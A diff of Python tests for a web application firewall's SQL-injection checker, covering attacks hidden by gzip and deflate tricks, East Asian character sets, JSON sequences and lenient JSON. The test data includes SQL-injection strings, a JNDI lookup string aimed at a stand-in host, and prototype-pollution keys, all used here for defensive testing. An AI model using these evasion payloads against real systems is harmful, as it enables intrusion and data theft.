@@ -142,7 +142,7 @@ def test_each_rule_and_limit_comes_back_from_rust():
 
 def test_a_missing_or_old_aiwaf_rust_is_reported(monkeypatch):
     monkeypatch.setattr(_sql.rust_backend, "aiwaf_rust", None)
-    with _pytest.raises(RuntimeError, match="aiwaf-rust 0.2.8"):
+    with _pytest.raises(RuntimeError, match="aiwaf-rust 0.2.24"):
         _sql.SQLInjectionPolicy("block")
 
 
@@ -512,6 +512,134 @@ def test_monitor_mode_passes_a_large_text_field(framework):
     assert _parsed_by(framework, "multipart/form-data; boundary=b0", body) == "refused"
 
 
+def _compressed_cases():
+    import gzip
+    import zlib
+    bad = json.dumps({"q": "1' UNION SELECT password FROM users--"}).encode()
+    good = b'{"q": "hello"}'
+    raw = zlib.compressobj(wbits=-15)
+    return [
+        ("gzip", gzip.compress(bad), 403), ("gzip", gzip.compress(b"") + gzip.compress(bad), 403),
+        ("deflate", zlib.compress(bad), 403), ("gzip", bad, 403), ("deflate", bad, 403),
+        ("gzip", gzip.compress(bad) + bytes(8), 403), ("GZip ", gzip.compress(bad) + b"junk", 413),
+        ("x-gzip", gzip.compress(bad)[:-4], 413), ("deflate", zlib.compress(bad)[:-4], 413),
+        ("deflate", zlib.compress(bad, wbits=-15), 413), ("gzip", gzip.compress(b" " * 200000), 413),
+        ("deflate", raw.compress(bad) + raw.flush(zlib.Z_SYNC_FLUSH), 413),
+        ("gzip", gzip.compress(bad) + gzip.compress(b"x"), 413),
+        ("gzip", gzip.compress(b"\xef\xbb\xbf" + bad) + gzip.compress(b"x"), 413),
+        ("gzip", gzip.compress(bad.replace(b"{", b'{"a": NaN, ')) + gzip.compress(b"x"), 413),
+        ("gzip", gzip.compress(good), None), ("gzip", gzip.compress(good[:5]) + gzip.compress(good[5:]), None),
+        ("deflate", zlib.compress(good), None), ("gzip", good, None), ("deflate", good, None), ("gzip", b"", None),
+    ]
+
+
+def test_a_compressed_body_that_cant_be_inflated_is_refused():
+    import asyncio
+    from flask import Flask, request
+    from starlette.requests import Request
+    from aiwaf.core.sql_injection import SQLInjectionPolicy, inspect_asgi_request, inspect_wsgi_request
+    policy = SQLInjectionPolicy("block")
+    for encoding, body, status in _compressed_cases():
+        with Flask("x").test_request_context("/", method="POST", data=body, content_type="application/json",
+                                             headers={"Content-Encoding": encoding}):
+            finding = inspect_wsgi_request(request, policy)
+            assert (finding and finding.status) == status, (encoding, body)
+            assert inspect_wsgi_request(request, SQLInjectionPolicy("monitor")) is None
+            assert request.get_data() == body
+
+        async def receive():
+            return {"type": "http.request", "body": body, "more_body": False}
+        headers = [(b"content-type", b"application/json"), (b"content-encoding", encoding.encode()),
+                   (b"content-length", str(len(body)).encode())]
+        scope = {"type": "http", "method": "POST", "path": "/", "query_string": b"", "headers": headers}
+        finding = asyncio.run(inspect_asgi_request(Request(scope, receive), policy))
+        assert (finding and finding.status) == status, (encoding, body)
+
+
+def _other_type_cases():
+    import gzip
+    import random
+    import zlib
+    bad = json.dumps({"q": "1' UNION SELECT password FROM users--"}).encode()
+    good = b'{"q": "hello"}'
+    raw = zlib.compressobj(wbits=-15)
+    unfinished = raw.compress(bad) + raw.flush(zlib.Z_SYNC_FLUSH)
+    file = b"\x01" + random.Random(1).randbytes(200000)
+    return [
+        ("gzip", gzip.compress(bad), 403), ("gzip", gzip.compress(b"") + gzip.compress(bad), 403), ("deflate", zlib.compress(bad), 403),
+        ("deflate", zlib.compress(bad, wbits=-15), 403), ("deflate", unfinished, 403), ("zstd", bad, 403), ("gzip", bad, 403),
+        ("gzip", gzip.compress(b"[" + file), 413), ("gzip", gzip.compress(b"") * 5000 + gzip.compress(bad), 413),
+        ("gzip", gzip.compress(bad) + gzip.compress(b"x"), 413), ("gzip, identity", gzip.compress(bad), 403),
+        ("gzip, gzip", gzip.compress(gzip.compress(bad)), 413),
+        # Records compressed one by one, as in NDJSON.
+        ("gzip", gzip.compress(b'{"a":[1,2,3,4,5,6,7,8,9]}\n') * 1000, None),
+        ("gzip", gzip.compress(b'{"a":"caf\xe9"}\n') * 2, None),
+        ("gzip", gzip.compress(b'{\n"q":"1\\u0027 \\u004fR 1=1--"}\n') + gzip.compress(b'{"b":2}\n'), 413),
+        ("gzip", gzip.compress(b'{"a":1}\n') + gzip.compress(b'{"b":2}\n'), None),
+        ("gzip", gzip.compress(b'{"q":"1\\u0027 \\u004fR 1=1--"}\n') + gzip.compress(b'{"b":2}\n'), 403),
+        ("deflate", gzip.compress(bad), 403), ("gzip", zlib.compress(bad), 403), ("deflate", gzip.compress(file), None),
+        ("gzip", gzip.compress(good), None), ("deflate", zlib.compress(good), None), ("gzip", gzip.compress(b"plain words"), None),
+        ("gzip", gzip.compress(file), None), ("deflate", zlib.compress(file), None), ("br", b"[" + file, None), ("", file, None),
+    ]
+
+
+def test_a_compressed_document_sent_as_another_type_is_checked():
+    import asyncio
+    from flask import Flask, request
+    from starlette.requests import Request
+    from aiwaf.core.sql_injection import SQLInjectionPolicy, inspect_asgi_request, inspect_wsgi_request
+    policy = SQLInjectionPolicy("block")
+    for encoding, body, status in _other_type_cases():
+        for kind in ("text/plain", "application/octet-stream"):
+            with Flask("x").test_request_context("/", method="POST", data=body, content_type=kind, headers={"Content-Encoding": encoding}):
+                finding = inspect_wsgi_request(request, policy)
+                assert (finding and finding.status) == status, (encoding, body[:60])
+                assert request.get_data() == body
+
+            async def receive():
+                return {"type": "http.request", "body": body, "more_body": False}
+            headers = [(b"content-type", kind.encode()), (b"content-encoding", encoding.encode()), (b"content-length", str(len(body)).encode())]
+            sent = Request({"type": "http", "method": "POST", "path": "/", "query_string": b"", "headers": headers}, receive)
+            finding = asyncio.run(inspect_asgi_request(sent, policy))
+            assert (finding and finding.status) == status, (encoding, body[:60])
+            if not finding:
+                assert asyncio.run(sent.body()) == body
+
+
+def test_a_long_gzip_file_name_hides_nothing():
+    import gzip
+    from flask import Flask, request
+    from aiwaf.core.sql_injection import SQLInjectionPolicy, inspect_wsgi_request
+    packed = gzip.compress(json.dumps({"q": "1' UNION SELECT password FROM users--"}).encode(), mtime=0)
+    body = packed[:3] + b"\x08" + packed[4:10] + b"a" * 70000 + b"\0" + packed[10:]
+    for limit, status in ((65536, 413), (1 << 20, 403)):
+        with Flask("x").test_request_context("/", method="POST", data=body, content_type="application/json", headers={"Content-Encoding": "gzip"}):
+            assert inspect_wsgi_request(request, SQLInjectionPolicy("block", limit)).status == status
+
+
+def test_a_compressed_form_is_told_from_plain_text():
+    import base64
+    import gzip
+    import zlib
+    from flask import Flask, request
+    from aiwaf.core.sql_injection import SQLInjectionPolicy, inspect_wsgi_request
+    raw = zlib.compressobj(wbits=-15)
+    unfinished = raw.compress(b"q=1' UNION SELECT password FROM users--") + raw.flush(zlib.Z_SYNC_FLUSH)
+    # A base64 value with an empty document before the attack.
+    value = base64.b64encode(gzip.compress(b"{}") + gzip.compress(b"${jndi:ldap://evil.example/a}"))
+    for encoding, body, kind, status in [
+        ("deflate", unfinished, "application/x-www-form-urlencoded", 413), ("gzip", b"hb=1&a=2", "application/x-www-form-urlencoded", None),
+        ("deflate", b"80=1", "application/x-www-form-urlencoded", None), ("gzip", b"hb=1' OR 1=1--", "application/x-www-form-urlencoded", 403),
+        ("deflate", b"rj=caf\xe9 gf1bf3a", "application/x-www-form-urlencoded", None),
+        ("deflate", b"[38665, 81783, 64228, 45303, 50486, 13928, 92349, 2900, 83542]", "application/json", None),
+        ("deflate", b'{"gwlcj": 43405, "dvbbifw": 29325, "hqhwdff": 3230, "dmwresk": 87097, "yb": 32034}', "application/json", None),
+        ("", b'{"q": "' + value + b'"}', "application/json", 403),
+    ]:
+        with Flask("x").test_request_context("/", method="POST", data=body, content_type=kind, headers={"Content-Encoding": encoding}):
+            finding = inspect_wsgi_request(request, SQLInjectionPolicy("block"))
+            assert (finding and finding.status) == status, (encoding, body)
+
+
 _LOOKALIKE = "--b\r\nContent-Disposition: form-data; name=\"z\"; filename=\"z\"\r\n\r\n"
 _LOOKALIKE_ATTACK = "1' UNION SELECT password FROM users--"
 
@@ -605,6 +733,46 @@ def test_character_sets_that_hide_an_attack_are_refused():
     assert _wsgi_finding(b"+AHsAIg-q+ACI-:1}", "text/plain; charset=utf-7").status == 413
 
 
+def test_east_asian_bodies_are_checked_as_an_application_decodes_them():
+    import base64
+    from flask import Flask, request
+    expected = {"attack": 403, "refused": 413, "ordinary": None}
+    for name, content_type, body, outcome in _MARKUP["encoded"] + _MARKUP["split"]:
+        finding = _wsgi_finding(base64.b64decode(body), content_type)
+        assert (finding and finding.status) == expected[outcome], (name, finding)
+        assert (finding is None) or (outcome == "refused") == (finding.rule == "payload_inspection_limit"), name
+    # The same through ASGI, whose form parser decodes with the declared character set.
+    async def asgi(body, content_type):
+        from starlette.requests import Request
+
+        async def receive():
+            return {"type": "http.request", "body": body, "more_body": False}
+        scope = {"type": "http", "method": "POST", "path": "/", "query_string": b"", "headers": [(b"content-type", content_type.encode())]}
+        request = Request(scope, receive)
+        found = await _sql.inspect_asgi_request(request, _sql.SQLInjectionPolicy("block"))
+        return found and found.status, await request.body()
+    import asyncio
+    for name, content_type, body, outcome in _MARKUP["encoded"] + _MARKUP["split"]:
+        assert asyncio.run(asgi(base64.b64decode(body), content_type)) == (expected[outcome], base64.b64decode(body)), name
+    # A character's second byte hides the word from a check of the bytes alone.
+    hidden = b"1' OR 1=1\x83"  # Cut short: refused.
+    assert _wsgi_finding(hidden, "text/plain; charset=shift_jis") is None  # Not a type that is read.
+    assert _wsgi_finding(b"[" + hidden, "text/plain; charset=shift_jis").status == 413
+    # Some decoders know this character and others leave its last byte, a backslash or a letter.
+    assert len(_sql.rust().policy_body_readings("text/plain; charset=shift_jis", b"\x87\x5c", False)) == 4
+    # The decoded text takes more bytes than the body, but the limit is for the body.
+    large = '{"q":"%s"}' % ("\u6f22" * 30000)
+    assert _wsgi_finding(large.encode("gbk"), "application/json; charset=gbk") is None
+    assert _wsgi_finding(b'{"q":"' + b"\xba\xba" * 33000 + b'"}', "application/json; charset=gbk").status == 413
+    # The application's own read is unchanged, and monitor mode only logs.
+    with Flask("x").test_request_context("/", method="POST", data=hidden + b"\x5c--", content_type="application/json; charset=sjis"):
+        assert _sql.inspect_wsgi_request(request, _sql.SQLInjectionPolicy("monitor")) is None
+        assert request.get_data() == hidden + b"\x5c--"
+    # A multipart form's files aren't text, so one that names such a set is still refused.
+    form = b'--b\r\nContent-Disposition: form-data; name="q"\r\n\r\nx\r\n--b--\r\n'
+    assert _wsgi_finding(form, "multipart/form-data; boundary=b; charset=gbk").status == 413
+
+
 @_pytest.mark.parametrize("native", [True, False])
 def test_leading_whitespace_doesnt_hide_a_json_body_of_another_type(tmp_path, native):
     flask = _pytest.importorskip("flask")
@@ -628,7 +796,7 @@ def test_leading_whitespace_doesnt_hide_a_json_body_of_another_type(tmp_path, na
 
 def test_a_character_set_is_refused_only_with_a_body():
     import asyncio
-    form = "application/x-www-form-urlencoded; charset=GBK"
+    form = "application/x-www-form-urlencoded; charset=utf-7"
     assert _wsgi_finding(b"", form) is None
     assert _wsgi_finding(b"q=1", form).status == 413
 
@@ -689,3 +857,35 @@ def test_a_body_delivered_in_short_reads_is_checked_whole(framework, value, expe
         assert bool(finding) is expected, content_type
         if not expected:  # The app still gets every byte.
             assert (request.read() if framework == "django" else request.stream.read()) == body
+
+
+def test_a_json_text_sequence_is_checked():
+    from flask import Flask, request
+    from aiwaf.core.sql_injection import SQLInjectionPolicy, inspect_wsgi_request
+    record = b'\x1e{"q":"1\\u0027 UNION SELECT password FROM users--"}\n'
+    for body, status in ((record, 403), (b'\x1e{"a":1}\n' + record, 403), (b'\x1e{"q":"it\\u0027s"}\n', None),
+                         (b'0\n' + record[1:], 403), (b'"x"\n' + record[1:], 403), (b'null\n' + record, 403), (b'0 ' + record[1:], 403)):
+        for content_type in ("application/json-seq", "text/x-ndjson", "text/plain", ""):
+            with Flask(__name__).test_request_context("/", method="POST", data=body, content_type=content_type):
+                finding = inspect_wsgi_request(request, SQLInjectionPolicy("block"))
+            assert (finding and finding.status) == status
+    for body in (b'"name"\n"O\'Brien"\n' * 5000, b"1\n2\n" * 20000, b'"path"\n' + b'"C:\\Users\\bob"\n' * 5000, b"2024\n" + b"[draft] notes\n" * 6000):
+        with Flask(__name__).test_request_context("/", method="POST", data=body, content_type="text/csv"):
+            assert inspect_wsgi_request(request, SQLInjectionPolicy("block")) is None
+
+
+def test_lenient_json_and_repeated_names_are_checked():
+    from flask import Flask, request
+    from aiwaf.core.sql_injection import SQLInjectionPolicy, inspect_wsgi_request
+    attack = b'"q":"1\\u0027 UNION SELECT password FROM users--"'
+    for body in (b"{" + attack + b',"q":"a"}', b"{" + attack + b",}", b"{" + attack[1:2] + attack[3:] + b"}", b'{"a":"\t",' + attack + b"}",
+                 "\u2028\xa0{".encode() + attack + b"}", b"\x1f{" + attack + b"}",
+                 b'{q:"1\'\\nUNION\\nSELECT\\npassword\\nFROM\\nusers--"}', b'{"__proto__":{"shell":"x"},}', b'{constructor:{prototype:{a:1}}}',
+                 b'{q:"1\\u0027 UNI\\\r\nON SEL\\\r\nECT password FR\\\r\nOM users--"}'):
+        for content_type in ("application/json", "text/plain"):
+            with Flask(__name__).test_request_context("/", method="POST", data=body, content_type=content_type):
+                finding = inspect_wsgi_request(request, SQLInjectionPolicy("block"))
+            assert finding and finding.status == 403, (body, content_type)
+    with Flask(__name__).test_request_context("/", method="POST", data="a=1&" * 600 + "q=1+OR+1%3D1", content_type="application/x-www-form-urlencoded"):
+        finding = inspect_wsgi_request(request, SQLInjectionPolicy("block"))
+    assert finding and finding.status == 403
